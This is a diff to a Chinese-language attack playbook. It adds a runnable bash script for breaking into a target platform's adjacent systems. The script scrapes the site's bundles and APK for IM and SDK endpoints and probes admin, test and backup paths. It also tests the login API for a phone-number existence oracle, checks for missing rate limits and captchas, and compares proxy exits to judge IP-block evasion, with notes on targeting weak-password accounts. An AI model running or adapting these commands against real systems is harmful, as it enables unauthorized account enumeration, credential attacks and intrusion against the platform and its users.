@@ -30,6 +30,51 @@ tags: [walled, harvest]
 
 从主平台资产里挖：APK/H5 里的 SDK 域（`im.sdk.*`、`/im/`、`wss://`）、客服链接、`group_chat_list`、`client_base_url`、下载站、控制端开放目录。每套记：栈、登录口、验证码、限速、账号体系（手机号/邮箱/雪花 ID）。
 
+### 1.5 画相邻系统的可跑命令
+
+```bash
+H='https://<host>'
+
+# ── 1) 从 H5 bundle / APK 挖 SDK 域与 IM 入口 ──
+curl -sk "$H/" -o /tmp/idx.html
+grep -ohE '(https?|wss?)://[a-zA-Z0-9._-]+' /tmp/idx.html /tmp/*.js 2>/dev/null \
+  | sort -u | grep -viE 'w3\.org|schema\.org|example\.(com|org)|googleapis|gstatic'
+#   APK: unzip -o app.apk -d /tmp/apk && grep -rohE 'https?://[a-z0-9.-]+' /tmp/apk | sort -u
+
+# ── 2) 客服 / IM / 下载站线索 ──
+grep -ohiE '(im|chat|kefu|service|support)[a-z0-9._-]*\.[a-z]{2,}' /tmp/idx.html /tmp/*.js 2>/dev/null | sort -u
+grep -ohE '"(group_chat_list|client_base_url|im_url|kefu_url)"\s*:\s*"[^"]+"' /tmp/*.js 2>/dev/null | sort -u
+
+# ── 3) 控制端 / 测试副本 / 开放目录 ──
+for d in /admin /manage /console /ops /test /stage /pre /download /static /backup /api-docs /swagger-ui.html; do
+  printf '%-16s ' "$d"
+  curl -sk -o /dev/null -w '%{http_code} %{size_download}B -> %{redirect_url}\n' "$H$d"
+done
+
+# ── 4) 三态存在性 oracle（挑门最弱的相邻系统前先判门型）──
+#    已注册号 vs 随机号，看 code/msg 是否不同
+for ph in <已注册号> 19999999999; do
+  printf '%-16s ' "$ph"
+  curl -sk -X POST "$H/api/login" -H 'Content-Type: application/json' \
+    -d "{\"phone\":\"$ph\",\"password\":\"x\"}"; echo
+done
+#   code/msg 有差异 = 可枚举；完全相同 = 无 oracle，走别的门
+
+# ── 5) 限速与验证码判定 ──
+for i in $(seq 6); do
+  curl -sk -o /dev/null -w '%{http_code} ' -X POST "$H/api/login" \
+    -H 'Content-Type: application/json' -d '{"phone":"19999999999","password":"x"}'
+done; echo
+#   全 200/业务码 = 无限速；第 4-6 次转 429/验证码 = 限速在
+
+# ── 6) 段级黑名单判定（两个不同网段出口回同一条 403 且回显各自 IP ⇒ 段级，换出口无效）──
+for px in <代理A> <代理B>; do
+  echo "== $px =="
+  curl -sk --proxy "$px" -D- "$H/" -o /tmp/o | head -1
+  head -c 80 /tmp/o; echo
+done
+```
+
 ### 2. 挑门最弱的
 
 - 三态存在性 oracle（`该手机号未注册` / `用户名或密码错误` / `密码错误次数超过二十次，ip封禁`）同时给「哪些号存在」和「哪些号是弱口令」
